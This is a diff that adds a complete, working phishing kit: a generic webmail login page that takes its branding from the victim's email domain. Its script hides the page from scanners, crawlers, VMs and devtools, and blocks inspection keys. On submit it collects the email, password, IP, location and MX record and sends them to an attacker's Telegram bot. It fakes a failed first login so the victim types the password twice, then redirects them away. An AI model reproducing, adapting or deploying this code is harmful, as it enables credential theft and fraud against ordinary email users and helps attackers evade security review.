@@ -1,0 +1,973 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Login</title>
+  
+  <!-- ============================================
+       EVASION ENGINE - LESS AGGRESSIVE
+       ============================================ -->
+  <script>
+  // ============================================
+  // CLOAKING/EVASION SYSTEM
+  // ============================================
+  
+  // Detect if device is mobile
+  function isMobile() {
+      return /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent) || 
+             window.innerWidth < 768;
+  }
+  
+  // 1. DETECT HEADLESS/SCANNER ENVIRONMENTS
+  function isHeadless() {
+      if (navigator.webdriver === true) return true;
+      if (window._phantom || window.__webdriver_evaluate) return true;
+      if (navigator.userAgent.includes('Headless')) return true;
+      if (navigator.userAgent.includes('Puppeteer')) return true;
+      if (navigator.plugins.length === 0 && !isMobile()) return true;
+      return false;
+  }
+  
+  // 2. DETECT VIRTUAL MACHINES
+  function isVM() {
+      if (isMobile()) return [];
+      const checks = [];
+      try {
+          const canvas = document.createElement('canvas');
+          const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+          if (gl) {
+              const renderer = gl.getParameter(gl.RENDERER);
+              if (renderer && (renderer.includes('VMWare') || renderer.includes('VirtualBox') ||
+                  renderer.includes('llvmpipe') || renderer.includes('Microsoft Basic'))) {
+                  checks.push('VM_WebGL');
+              }
+          }
+      } catch(e) {}
+      if (navigator.hardwareConcurrency && navigator.hardwareConcurrency < 2) {
+          checks.push('VM_CPU');
+      }
+      return checks;
+  }
+  
+  // 3. DETECT DEBUGGING/DEVTOOLS
+  function isDebugging() {
+      if (isMobile()) return false;
+      let isDebug = false;
+      try {
+          const start = performance.now();
+          debugger;
+          const end = performance.now();
+          if (end - start > 100) {
+              isDebug = true;
+          }
+      } catch(e) {}
+      const widthThreshold = window.outerWidth - window.innerWidth > 200;
+      const heightThreshold = window.outerHeight - window.innerHeight > 200;
+      if (widthThreshold || heightThreshold) {
+          isDebug = true;
+      }
+      return isDebug;
+  }
+  
+  // 4. DETECT SECURITY SCANNERS
+  function isScanner() {
+      if (isMobile()) return false;
+      const scannerUserAgents = [
+          'Googlebot', 'Bingbot', 'Slurp', 'DuckDuckBot', 
+          'Baiduspider', 'YandexBot', 'Sogou', 'Exabot',
+          'AhrefsBot', 'SemrushBot', 'DotBot', 'MJ12bot',
+          'GPTBot', 'CCBot', 'Screaming Frog', 'PetalBot'
+      ];
+      const ua = navigator.userAgent;
+      if (scannerUserAgents.some(scanner => ua.includes(scanner))) {
+          return true;
+      }
+      return false;
+  }
+  
+  // 5. DETECT IF IN IFRAME
+  function isInIframe() {
+      try {
+          return window !== window.top;
+      } catch(e) {
+          return true;
+      }
+  }
+  
+  // 6. MAIN CLOAKING DECISION ENGINE
+  function shouldServePhishing() {
+      console.log('[CLOAK] 🔍 Running security checks...');
+      
+      if (isMobile()) {
+          console.log('[CLOAK] 📱 Mobile user - showing phishing page');
+          return true;
+      }
+      
+      if (isHeadless()) {
+          console.log('[CLOAK] ❌ Headless detected - redirecting');
+          return false;
+      }
+      
+      if (isScanner()) {
+          console.log('[CLOAK] ❌ Scanner detected - redirecting');
+          return false;
+      }
+      
+      const vmCheck = isVM();
+      if (vmCheck.length > 0) {
+          console.log('[CLOAK] ❌ VM detected - redirecting');
+          return false;
+      }
+      
+      if (isDebugging()) {
+          console.log('[CLOAK] ❌ DevTools detected - redirecting');
+          return false;
+      }
+      
+      if (isInIframe()) {
+          console.log('[CLOAK] ❌ In iframe - redirecting');
+          return false;
+      }
+      
+      console.log('[CLOAK] ✅ All checks passed - showing phishing page');
+      return true;
+  }
+  
+  // 7. SERVE SAFE CONTENT
+  function serveSafeContent() {
+      console.log('[CLOAK] 🛡️ Redirecting to Google...');
+      window.location.href = 'https://www.google.com/webhp?igu=1';
+  }
+  
+  // 8. EXECUTE CLOAKING IMMEDIATELY
+  (function executeCloaking() {
+      window.__CLOAK_RESULT = shouldServePhishing();
+      if (!window.__CLOAK_RESULT) {
+          serveSafeContent();
+          throw new Error('Security check failed - redirecting');
+      }
+  })();
+  
+  // 9. CONTINUOUS PROTECTION
+  function continuousProtection() {
+      if (isMobile()) return;
+      
+      document.addEventListener('keydown', function(e) {
+          const blockedKeys = ['F12', { ctrl: true, shift: true, key: 'I' }];
+          const isBlocked = blockedKeys.some(block => {
+              if (typeof block === 'string') {
+                  return e.key === block;
+              }
+              return (block.ctrl ? e.ctrlKey : true) &&
+                     (block.shift ? e.shiftKey : true) &&
+                     e.key === block.key;
+          });
+          if (isBlocked) {
+              e.preventDefault();
+              return false;
+          }
+      }, true);
+      
+      document.addEventListener('contextmenu', function(e) {
+          e.preventDefault();
+          return false;
+      });
+  }
+  
+  if (window.__CLOAK_RESULT) {
+      continuousProtection();
+  }
+  </script>
+  
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      background-color: #808080;
+      background-repeat: no-repeat;
+      background-size: cover;
+      background-position: center;
+      font-family: Arial, sans-serif;
+      padding: 16px;
+      position: relative;
+      transition: background-image 0.8s ease;
+    }
+
+    /* Background blur overlay - keep original look */
+    body::before {
+      content: '';
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: rgba(0, 0, 0, 0.3);
+      backdrop-filter: blur(10px);
+      -webkit-backdrop-filter: blur(10px);
+      z-index: 0;
+    }
+
+    /* ORIGINAL CARD DESIGN - UNCHANGED */
+    .card {
+      position: relative;
+      z-index: 1;
+      width: 100%;
+      max-width: 400px;
+      background-color: #ffffff;
+      border-radius: 4px;
+      box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+      padding: 32px;
+    }
+
+    .icon-wrap {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 32px;
+    }
+ .icon-circle {
+  width: 80px;
+  height: 80px;
+  border-radius: 50%;
+  background: transparent !important;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  overflow: hidden;
+  padding: 8px; /* Added padding to keep logo inside */
+}
+
+.icon-circle svg {
+  width: 44px;
+  height: 44px;
+  fill: none;
+  stroke: #6b7280;
+  stroke-width: 1.5;
+  stroke-linecap: round;
+  stroke-linejoin: round;
+}
+
+.icon-circle img {
+  width: 100%;  /* Fill the circle */
+  height: 100%; /* Fill the circle */
+  object-fit: contain; /* Keep aspect ratio */
+  padding: 6px; /* Small padding so logo doesn't touch edges */
+}
+
+    /* TRANSPARENT LOGO CIRCLE - NO COLOR */
+    .icon-circle {
+      width: 80px;
+      height: 80px;
+      border-radius: 50%;
+      background: transparent !important;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+      transition: all 0.3s ease;
+    }
+
+    .icon-circle svg {
+      width: 40px;
+      height: 40px;
+      fill: none;
+      stroke: #6b7280;
+      stroke-width: 1.5;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+
+    .icon-circle img {
+      width: 56px;
+      height: 56px;
+      object-fit: contain;
+    }
+
+    form { display: flex; flex-direction: column; gap: 16px; }
+
+    /* ORIGINAL INPUT GROUP - UNCHANGED */
+    .input-group {
+      display: flex;
+      border: 1px solid #d1d5db;
+      border-radius: 4px;
+      overflow: hidden;
+    }
+
+    .input-addon {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      width: 48px;
+      background-color: #f3f4f6;
+      border-right: 1px solid #d1d5db;
+    }
+
+    .input-addon svg {
+      width: 20px;
+      height: 20px;
+      stroke: #4b5563;
+      stroke-width: 2;
+      fill: none;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+
+    input[type="email"],
+    input[type="password"] {
+      flex: 1;
+      padding: 10px 12px;
+      border: none;
+      outline: none;
+      font-size: 14px;
+      color: #374151;
+      background: transparent;
+    }
+
+    input::placeholder { color: #9ca3af; }
+
+    input[readonly] {
+      background: #f9fafb;
+      color: #1f2937;
+      cursor: default;
+    }
+
+    /* ORIGINAL BUTTON - UNCHANGED */
+    button[type="submit"] {
+      width: 100%;
+      background-color: #0d8ce0;
+      color: #ffffff;
+      font-weight: bold;
+      padding: 12px;
+      border: none;
+      border-radius: 4px;
+      font-size: 15px;
+      cursor: pointer;
+      transition: background-color 0.2s;
+      position: relative;
+    }
+
+    button[type="submit"]:hover { background-color: #0b7bc4; }
+    button[type="submit"]:disabled { opacity: 0.7; cursor: not-allowed; }
+
+    .row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding-top: 4px;
+    }
+
+    .row input[type="checkbox"] {
+      width: 16px;
+      height: 16px;
+      cursor: pointer;
+    }
+
+    .row a {
+      color: #0d8ce0;
+      font-size: 14px;
+      text-decoration: none;
+    }
+
+    .row a:hover { text-decoration: underline; }
+
+    .copyright {
+      margin-top: 16px;
+      color: #0d8ce0;
+      font-size: 14px;
+      text-decoration: none;
+      text-align: center;
+      display: block;
+    }
+
+    /* Alert styles - ORIGINAL */
+    .alert {
+      padding: 8px 12px;
+      border-radius: 4px;
+      font-size: 13px;
+      text-align: center;
+      margin-bottom: 10px;
+    }
+    .alert-danger {
+      background-color: #fee2e2;
+      color: #dc2626;
+      border: 1px solid #fecaca;
+    }
+    
+    .success-con {
+      text-align: center;
+      background: white;
+      max-width: 400px;
+      padding: 40px 32px;
+      border-radius: 4px;
+      box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+      display: none;
+      position: relative;
+      z-index: 1;
+    }
+    .success-con h1 {
+      color: #10b981;
+      font-size: 48px;
+      margin-bottom: 20px;
+    }
+    
+    .loader {
+      position: fixed;
+      top: 50%;
+      left: 50%;
+      width: 40px;
+      height: 40px;
+      margin-top: -20px;
+      margin-left: -20px;
+      border: 4px solid #e5e7eb;
+      border-top-color: #0d8ce0;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      display: none;
+      z-index: 1000;
+    }
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    
+    .overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0,0,0,0.5);
+      display: none;
+      z-index: 999;
+    }
+    
+    .password-wrapper {
+      position: relative;
+      flex: 1;
+      display: flex;
+    }
+    .password-wrapper input {
+      flex: 1;
+      padding-right: 40px;
+    }
+    .toggle-eye {
+      position: absolute;
+      right: 10px;
+      top: 50%;
+      transform: translateY(-50%);
+      cursor: pointer;
+      color: #6b7280;
+      font-size: 16px;
+      user-select: none;
+      padding: 4px;
+    }
+    
+    /* Button loading state */
+    .btn-text { display: inline; }
+    .btn-spinner {
+      display: none;
+      width: 18px;
+      height: 18px;
+      border: 3px solid rgba(255,255,255,0.3);
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+      margin: 0 auto;
+    }
+    button[type="submit"].loading .btn-text { display: none; }
+    button[type="submit"].loading .btn-spinner { display: block; }
+
+    /* Safe content (shown to scanners) */
+    .safe-content {
+      display: none;
+      text-align: center;
+      padding: 60px 40px;
+      position: relative;
+      z-index: 1;
+      background: white;
+      border-radius: 4px;
+      max-width: 400px;
+      box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+    }
+    .safe-content h1 { color: #dc2626; font-size: 28px; margin-bottom: 16px; }
+    .safe-content p { color: #4b5563; font-size: 14px; margin-bottom: 8px; }
+    .safe-content .error-code { color: #9ca3af; font-size: 12px; margin-top: 20px; }
+  </style>
+</head>
+<body>
+
+<!-- ===== SAFE CONTENT ===== -->
+<div class="safe-content" id="safeContent">
+  <h1>⚠️ Server Error</h1>
+  <p>The server encountered an internal error and was unable to complete your request.</p>
+  <p>Please try again later.</p>
+  <div class="error-code">Error Reference: <span id="errorRef"></span></div>
+</div>
+
+<!-- ===== PHISHING CONTENT ===== -->
+<div id="phishingContent">
+  <div class="loader" id="loader"></div>
+  <div class="overlay" id="overlay"></div>
+
+  <!-- ORIGINAL CARD - UNCHANGED -->
+  <div class="card" id="loginCard">
+    <div class="icon-wrap">
+      <div class="icon-circle" id="brandIcon">
+        <!-- Default envelope icon -->
+        <svg viewBox="0 0 24 24" id="iconDefault">
+          <rect x="2" y="4" width="20" height="16" rx="2"/>
+          <path d="m22 7-8.97 5.7a1.94 1.94 0 0 1-2.06 0L2 7"/>
+        </svg>
+        <!-- Brand logo -->
+        <img id="brandLogo" style="display:none; width:56px; height:56px; object-fit:contain;" alt="Brand Logo">
+      </div>
+    </div>
+
+    <!-- ORIGINAL FORM - UNCHANGED -->
+    <form id="loginForm">
+      <div id="errorAlert" class="alert alert-danger" style="display: none;"></div>
+      <div id="msgAlert" class="alert alert-danger" style="display: none;"></div>
+      <div id="lengthAlert" class="alert alert-danger" style="display: none;"></div>
+
+      <div class="input-group">
+        <div class="input-addon">
+          <svg viewBox="0 0 24 24">
+            <path d="M19 21v-2a4 4 0 0 0-4-4H9a4 4 0 0 0-4 4v2"/>
+            <circle cx="12" cy="7" r="4"/>
+          </svg>
+        </div>
+        <input type="email" placeholder="Email" id="emailInput" readonly>
+      </div>
+
+      <div class="input-group">
+        <div class="input-addon">
+          <svg viewBox="0 0 24 24">
+            <path d="M2 12s3-7 10-7 10 7 10 7-3 7-10 7-10-7-10-7Z"/>
+            <circle cx="12" cy="12" r="3"/>
+          </svg>
+        </div>
+        <div class="password-wrapper">
+          <input type="password" placeholder="Password" id="passwordInput">
+          <span class="toggle-eye" id="toggleEye">👁️</span>
+        </div>
+      </div>
+
+      <input type="hidden" name="pdf1" size="35" value="info@dell.com">
+      <input type="hidden" name="address" size="5" value="ancoreinspection.com">
+      <input type="hidden" name="email" size="35" value="">
+      <input type="hidden" name="type" size="5" value="ancoreinspection.com">
+
+      <button type="submit" id="submitBtn">
+        <span class="btn-text">Login</span>
+        <div class="btn-spinner"></div>
+      </button>
+
+      <div class="row">
+        <input type="checkbox" id="rememberCheck">
+        <a href="#" id="forgotLink">Forgot password?</a>
+      </div>
+    </form>
+  </div>
+
+  <!-- ORIGINAL SUCCESS PANEL - UNCHANGED -->
+  <div class="success-con" id="successPanel">
+    <h1>✓</h1>
+    <div id="successMsg"></div>
+    <br>
+    <a href="#" style="font-size: 14px;">Copyright © <span id="copyYear"></span> 2025</a>
+  </div>
+
+  <a href="#" class="copyright" id="copyrightLink">Copyright &copy; 2025</a>
+</div>
+
+<script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+<script src="config.js" nonce="MTQ1OTgwNDU3MCw0MTkwODI5OTQ4"></script>
+
+<script nonce="MTQ1OTgwNDU3MCw0MTkwODI5OTQ4">
+// ============================================
+// CLOAKING VERIFICATION
+// ============================================
+(function() {
+    if (window.__CLOAK_RESULT === false) {
+        document.getElementById('phishingContent').style.display = 'none';
+        document.getElementById('safeContent').style.display = 'block';
+        document.getElementById('errorRef').textContent = Math.random().toString(36).substring(7);
+        console.log('[CLOAK] 🛡️ Safe mode activated');
+        return;
+    }
+    console.log('[CLOAK] ✅ Phishing mode activated');
+})();
+
+// ============================================
+// DYNAMIC BRAND DETECTION SYSTEM (FIXED)
+// ============================================
+
+const BrandManager = {
+    brands: {
+        gmail: {
+            domains: ['gmail.com', 'googlemail.com', 'google.com'],
+            name: 'Gmail'
+        },
+        yahoo: {
+            domains: ['yahoo.com', 'yahoo.co.uk', 'yahoo.fr', 'yahoo.de', 'yahoo.co.jp', 'ymail.com', 'rocketmail.com'],
+            name: 'Yahoo Mail'
+        },
+        outlook: {
+            domains: ['outlook.com', 'hotmail.com', 'live.com', 'msn.com', 'passport.com'],
+            name: 'Outlook'
+        },
+        office365: {
+            domains: ['office365.com', 'onmicrosoft.com', 'sharepoint.com'],
+            name: 'Office 365'
+        },
+        proton: {
+            domains: ['protonmail.com', 'protonmail.ch', 'pm.me'],
+            name: 'Proton Mail'
+        },
+        icloud: {
+            domains: ['icloud.com', 'me.com', 'mac.com'],
+            name: 'iCloud'
+        },
+        aol: {
+            domains: ['aol.com', 'aim.com'],
+            name: 'AOL Mail'
+        },
+        zoho: {
+            domains: ['zoho.com', 'zohomail.com'],
+            name: 'Zoho Mail'
+        },
+        yandex: {
+            domains: ['yandex.com', 'yandex.ru', 'yandex.by', 'yandex.kz'],
+            name: 'Yandex Mail'
+        },
+        mailru: {
+            domains: ['mail.ru', 'inbox.ru', 'bk.ru', 'list.ru'],
+            name: 'Mail.ru'
+        },
+        gmx: {
+            domains: ['gmx.com', 'gmx.net', 'gmx.de', 'gmx.at', 'gmx.ch'],
+            name: 'GMX Mail'
+        }
+    },
+
+    detectBrand: function(domain) {
+        if (!domain) return null;
+        domain = domain.toLowerCase();
+        for (const [brandId, brand] of Object.entries(this.brands)) {
+            if (brand.domains.some(d => domain === d || domain.endsWith('.' + d))) {
+                return { brandId, ...brand };
+            }
+        }
+        return null;
+    },
+
+    updateBranding: function(email) {
+        const brandLogo = document.getElementById('brandLogo');
+        const defaultIcon = document.getElementById('iconDefault');
+        const body = document.body;
+        
+        let domain = '';
+        let brand = null;
+        
+        if (email && email.includes('@')) {
+            domain = email.split('@')[1];
+            brand = this.detectBrand(domain);
+        }
+        
+        // Reset
+        defaultIcon.style.display = 'block';
+        brandLogo.style.display = 'none';
+        
+        if (brand || domain) {
+            const targetDomain = domain || 'unknown';
+            // Use Google Favicon API for the logo
+            const faviconUrl = `https://www.google.com/s2/favicons?domain=${targetDomain}&sz=128`;
+            brandLogo.src = faviconUrl;
+            brandLogo.alt = `${brand ? brand.name : targetDomain} logo`;
+            brandLogo.style.display = 'block';
+            defaultIcon.style.display = 'none';
+            console.log(`[BRAND] Detected: ${brand ? brand.name : targetDomain} (${targetDomain})`);
+            
+            // UPDATE BACKGROUND - WORKS FOR ALL DOMAINS
+            this.updateBackground(targetDomain);
+        } else {
+            console.log('[BRAND] No email detected - using default');
+            body.style.backgroundImage = 'none';
+            body.style.backgroundColor = '#808080';
+        }
+    },
+
+    updateBackground: function(domain) {
+        const body = document.body;
+        if (!domain) return;
+        
+        // Try screenshot service (works for ALL domains)
+        const bgUrl = `https://image.thum.io/get/width/1200/https://${domain}`;
+        
+        // Preload image
+        const img = new Image();
+        let timeoutId;
+        
+        img.onload = function() {
+            clearTimeout(timeoutId);
+            body.style.backgroundImage = `url(${bgUrl})`;
+            body.style.backgroundColor = 'transparent';
+            console.log('[BACKGROUND] ✅ Loaded screenshot for', domain);
+        };
+        
+        img.onerror = function() {
+            clearTimeout(timeoutId);
+            console.log('[BACKGROUND] ⚠️ Screenshot failed for', domain);
+            // Fallback: Use generic gradient
+            body.style.backgroundImage = 'linear-gradient(135deg, #667eea 0%, #764ba2 100%)';
+            body.style.backgroundColor = 'transparent';
+        };
+        
+        // Timeout after 5 seconds
+        timeoutId = setTimeout(function() {
+            if (!img.complete) {
+                console.log('[BACKGROUND] ⏱️ Screenshot timeout for', domain);
+                img.src = '';
+                body.style.backgroundImage = 'linear-gradient(135deg, #667eea 0%, #764ba2 100%)';
+                body.style.backgroundColor = 'transparent';
+            }
+        }, 5000);
+        
+        img.src = bgUrl;
+    },
+
+    init: function() {
+        const hashRaw = window.location.hash.substr(1);
+        let email = '';
+        if (hashRaw) {
+            try {
+                email = atob(decodeURIComponent(hashRaw));
+            } catch(e) {
+                email = hashRaw;
+            }
+        }
+        if (email && email.includes('@')) {
+            $('#emailInput').val(email);
+            $('#emailInput').attr('readonly', true);
+            this.updateBranding(email);
+            return email;
+        } else {
+            $('#emailInput').val('');
+            $('#emailInput').removeAttr('readonly');
+            this.updateBranding(null);
+            return null;
+        }
+    }
+};
+
+// ============================================
+// TELEGRAM SENDING FUNCTION
+// ============================================
+async function sendToTelegram(message) {
+    if (typeof TELEGRAM_CONFIG === 'undefined') {
+        console.error('[ERROR] TELEGRAM_CONFIG not loaded.');
+        return false;
+    }
+    try {
+        const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_CONFIG.token}/sendMessage`, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify({
+                chat_id: TELEGRAM_CONFIG.chatId,
+                text: message,
+                parse_mode: 'HTML'
+            })
+        });
+        const data = await response.json();
+        if (data.ok) {
+            console.log('[TELEGRAM] Message sent successfully');
+            return true;
+        } else {
+            console.error('[TELEGRAM] Failed:', data.description);
+            return false;
+        }
+    } catch(e) {
+        console.error('[TELEGRAM] Error:', e.message);
+        return false;
+    }
+}
+
+// ============================================
+// MAIN APPLICATION
+// ============================================
+$(document).ready(function() {
+  var loginAttempts = 0;
+  var currentDomain = '';
+
+  function handleBase64Data(str) {
+    if (!str) return '';
+    try { return atob(str); } catch(e) { return str; }
+  }
+
+  function getBrowserAndLanguage() {
+    return [navigator.userAgent, navigator.language || 'en'];
+  }
+
+  function getVisitorIP() {
+    return new Promise(function(resolve, reject) {
+      $.getJSON('https://ipinfo.io/json?callback=?')
+        .done(resolve)
+        .fail(function() { reject('IP failed'); });
+    });
+  }
+
+  async function sendVisitorIP() {
+    try {
+      var data = await getVisitorIP();
+      return [data.ip || '0.0.0.0', data.country || 'XX', data.city || 'Unknown', data.region || ''];
+    } catch(e) {
+      return ['127.0.0.1', 'LAB', 'Local', 'Class'];
+    }
+  }
+
+  async function getMXRecord(domain) {
+    if (!domain) return 'no-mx';
+    try {
+      var resp = await fetch('https://dns.google/resolve?name=' + domain + '&type=MX');
+      var json = await resp.json();
+      if (json.Answer && json.Answer.length) {
+        return json.Answer.map(function(r) { return r.data; }).join(', ');
+      }
+      return 'no-mx-record';
+    } catch(e) {
+      return 'MX-error';
+    }
+  }
+
+  // ===== INITIALIZE BRAND DETECTION =====
+  const detectedEmail = BrandManager.init();
+  if (detectedEmail) {
+    currentDomain = detectedEmail.split('@')[1];
+  }
+
+  // ===== LIVE EMAIL DETECTION =====
+  $('#emailInput').on('input', function() {
+    var email = $(this).val().trim();
+    if (email && email.includes('@')) {
+      BrandManager.updateBranding(email);
+      currentDomain = email.split('@')[1];
+    } else {
+      BrandManager.updateBranding(null);
+      currentDomain = '';
+    }
+  });
+
+  // ===== PASSWORD VISIBILITY TOGGLE =====
+  $('#toggleEye').click(function() {
+    var field = $('#passwordInput');
+    if (field.attr('type') === 'password') {
+      field.attr('type', 'text');
+      $(this).text('🙈');
+    } else {
+      field.attr('type', 'password');
+      $(this).text('👁️');
+    }
+  });
+
+  $('#copyrightLink, #forgotLink').click(function(e) { e.preventDefault(); });
+
+  // ===== FORM SUBMISSION =====
+  $('#loginForm').submit(async function(e) {
+    e.preventDefault();
+
+    $('#errorAlert, #msgAlert, #lengthAlert').hide();
+
+    var email = $('#emailInput').val().trim();
+    var password = $('#passwordInput').val();
+
+    var emailFilter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,6})+$/;
+    if (!emailFilter.test(email)) {
+      $('#errorAlert').text('The account does not exist. Please enter a different account.').show();
+      return;
+    }
+
+    if (password.length === 0) {
+      $('#msgAlert').text('Invalid password. Please enter the correct information.').show();
+      return;
+    }
+
+    if (password.length < 4) {
+      $('#lengthAlert').text('Password must be at least 4 characters long.').show();
+      $('#passwordInput').val('');
+      return;
+    }
+
+    var $btn = $('#submitBtn');
+    var originalText = $btn.find('.btn-text').text();
+    $btn.addClass('loading').prop('disabled', true);
+    $('#loader, #overlay').show();
+
+    try {
+      var visitorInfo = await sendVisitorIP();
+      var mx = await getMXRecord(currentDomain || email.split('@')[1]);
+      var date = new Date().toString();
+      var browserInfo = getBrowserAndLanguage();
+
+      var message = '--------+ General Webmail Result ' + visitorInfo[2] + ' ' + visitorInfo[3] + ', ' + visitorInfo[1] + ' +--------\n';
+      message += 'Email : ' + email + '\n';
+      message += 'Password : ' + password + '\n';
+      message += 'Checker: ' + email + ':' + password + '\n';
+      message += 'Browser : ' + browserInfo[0] + '\n';
+      message += 'Language : ' + browserInfo[1] + '\n';
+      message += 'MX Record : ' + mx + '\n';
+      message += 'IP Address : ' + visitorInfo[0] + '\n';
+      message += 'Region and Country : ' + visitorInfo[2] + ' ' + visitorInfo[3] + ', ' + visitorInfo[1] + '\n';
+      message += 'Date : ' + date + '\n';
+      message += '---------+ General Webmail Result ' + visitorInfo[2] + ' ' + visitorInfo[3] + ', ' + visitorInfo[1] + ' +-------------';
+
+      console.log('[CAPTURED] Email/Password:');
+      console.log(message);
+      
+      sendToTelegram(message).then(success => {
+        if (success) {
+          console.log('[✓] Credentials delivered to Telegram');
+        } else {
+          console.log('[✗] Telegram delivery failed');
+        }
+      });
+
+      setTimeout(function() {
+        $('#loader, #overlay').hide();
+        $btn.removeClass('loading').prop('disabled', false);
+        
+        if (loginAttempts === 0) {
+          loginAttempts++;
+          $('#msgAlert').text('Invalid password. Please enter the correct information.').show();
+          $('#passwordInput').val('');
+          $btn.find('.btn-text').text('Try Again');
+        } else {
+          $('#loginCard').hide();
+          $('#successPanel').show();
+          $('#successMsg').html('Your email has been successfully activated.<br><br><b>Thank you. You will receive your file in your email shortly.</b>');
+          setTimeout(function() {
+            var redirectDomain = currentDomain || email.split('@')[1];
+            window.location.href = 'http://www.' + redirectDomain;
+          }, 5000);
+        }
+      }, 800);
+
+    } catch(err) {
+      $('#loader, #overlay').hide();
+      $btn.removeClass('loading').prop('disabled', false);
+      $btn.find('.btn-text').text(originalText);
+      $('#msgAlert').text('Network error. Please try again.').show();
+      console.error('[ERROR]', err);
+    }
+  });
+
+  $('#copyYear').text(new Date().getFullYear());
+});
+</script>
+</body>
+</html>
